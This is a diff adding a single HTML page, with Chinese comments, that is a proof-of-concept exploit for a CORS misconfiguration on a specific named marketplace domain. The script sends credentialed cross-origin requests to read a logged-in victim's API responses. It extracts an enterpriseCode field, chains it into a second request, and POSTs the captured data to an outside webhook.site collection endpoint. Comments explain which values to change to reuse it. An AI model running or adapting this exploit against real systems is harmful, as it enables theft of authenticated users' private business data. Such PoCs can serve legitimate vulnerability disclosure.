@@ -1,0 +1,150 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<title>CORS chain PoC</title>
+</head>
+<body>
+<h3>CORS 链式验证</h3>
+<pre id="out">running...</pre>
+
+<script>
+(async function () {
+  const out = document.getElementById('out');
+  const log = [];
+  const show = (m) => { log.push(m); out.textContent = log.join('\n'); };
+
+  // ======================== 配置区（通常只改这里） ========================
+  const TARGET     = 'https://hema-marketplace.hemaos.com';
+  const COLLECT    = 'https://webhook.site/89ffa93d-d238-4eec-a5ea-a60b5186e1a6';  // 改成你自己的收集端
+
+  // 第一个接口路径（返回 JSON，从中取值）
+  const PATH_1     = '/applyFlow?merchantCode=HM&merchantType=13';
+
+  // 第二个接口路径模板：{v} 会被替换成取到的值
+  //   路径段形式: '/b/b/b/{v}'
+  //   查询串形式: '/b/b/b?code={v}'   ← 若第二个接口的参数名不同，这里要同步改
+  const PATH_2     = '/enterprise/{v}';
+
+  // 要取的字段名（大小写不敏感；字段埋在数组/多层对象里都能找到）
+  const PARAM_NAME = 'enterpriseCode';
+
+  // 可选：若第一个接口需要额外的固定参数，写在这里（没有就留 null）
+  //   例: '/a/a/a?type=13'
+  const PATH_1_EXTRA = null;
+  // =======================================================================
+
+  // 带凭证的跨域 GET（CORS 缺陷成立时响应可被 JS 读取）
+  async function getJSON(url) {
+    const res = await fetch(url, {
+      credentials: 'include',
+      mode: 'cors',
+      headers: { 'Accept': 'application/json' }
+    });
+    const text = await res.text();
+    let data = null;
+    try { data = JSON.parse(text); } catch (e) { /* 非 JSON 则保留原文 */ }
+    return { status: res.status, data: data, text: text };
+  }
+
+  // 标记"已找到但值本身是 null"，与"没找到"区分开
+  const FOUND = { __found: true };
+  const NOT_FOUND = { __found: false };
+
+  /**
+   * 递归查找字段：支持数组、嵌套对象、大小写不敏感
+   */
+  function deepFind(obj, name, depth) {
+    if (obj === null || obj === undefined || depth > 8) return NOT_FOUND;
+    const want = String(name).toLowerCase();
+
+    if (Array.isArray(obj)) {
+      for (const item of obj) {
+        const r = deepFind(item, name, depth + 1);
+        if (r !== NOT_FOUND) return r;
+      }
+      return NOT_FOUND;
+    }
+
+    if (typeof obj === 'object') {
+      // 先在本层精确匹配（大小写不敏感）
+      for (const k of Object.keys(obj)) {
+        if (k.toLowerCase() === want) {
+          return { __found: true, value: obj[k], path: k };
+        }
+      }
+      // 再递归到子对象/数组
+      for (const k of Object.keys(obj)) {
+        const r = deepFind(obj[k], name, depth + 1);
+        if (r !== NOT_FOUND) {
+          return { __found: true, value: r.value, path: r.path };
+        }
+      }
+    }
+    return NOT_FOUND;
+  }
+
+  // 把取到的值转成适合拼进 URL 的字符串
+  function toStr(v) {
+    if (v === null || v === undefined) return '';
+    if (typeof v === 'object') return JSON.stringify(v);
+    return String(v);
+  }
+
+  try {
+    // ---------- 第一步：请求第一个接口 ----------
+    const url1 = TARGET + PATH_1 + (PATH_1_EXTRA || '');
+    show('[1] GET ' + url1);
+    const first = await getJSON(url1);
+    show('    status=' + first.status);
+    show('    body=' + first.text.slice(0, 400));
+
+    if (first.status !== 200) throw new Error('第一步失败，status=' + first.status);
+
+    // ---------- 取值（递归查找，字段名大小写不敏感） ----------
+    const hit = deepFind(first.data, PARAM_NAME, 0);
+    if (hit === NOT_FOUND) {
+      throw new Error('响应中未找到字段 "' + PARAM_NAME + '"，实际 body: ' + first.text.slice(0, 250));
+    }
+    const raw = hit.value;
+    const value = toStr(raw);
+    show('[2] 取得 ' + PARAM_NAME + ' = ' + value + '   (字段位置: ' + hit.path + ')');
+
+    if (value === '') throw new Error('字段 "' + PARAM_NAME + '" 的值为空');
+
+    // ---------- 第二步：用取到的值请求第二个接口 ----------
+    const url2 = TARGET + PATH_2.replace('{v}', encodeURIComponent(value));
+    show('[3] GET ' + url2);
+    const second = await getJSON(url2);
+    show('    status=' + second.status);
+    show('    body=' + second.text.slice(0, 600));
+
+    if (second.status !== 200) throw new Error('第二步失败，status=' + second.status);
+
+    // ---------- 第三步：把第二个接口的响应体外传到自己的服务器 ----------
+    const payload = JSON.stringify({
+      source: 'aaatarget.com',
+      param: PARAM_NAME,
+      value: value,
+      endpoint: url2.replace(TARGET, ''),
+      response: second.data !== null ? second.data : second.text,
+      ts: new Date().toISOString()
+    });
+
+    show('[4] POST -> ' + COLLECT);
+    const sent = await fetch(COLLECT, {
+      method: 'POST',
+      mode: 'cors',
+      headers: { 'Content-Type': 'application/json' },
+      body: payload
+    });
+    show('    收集端 status=' + sent.status);
+
+    show('\n[OK] 链式请求 + 外传完成');
+  } catch (err) {
+    show('\n[FAIL] ' + err.name + ': ' + err.message);
+  }
+})();
+</script>
+</body>
+</html>
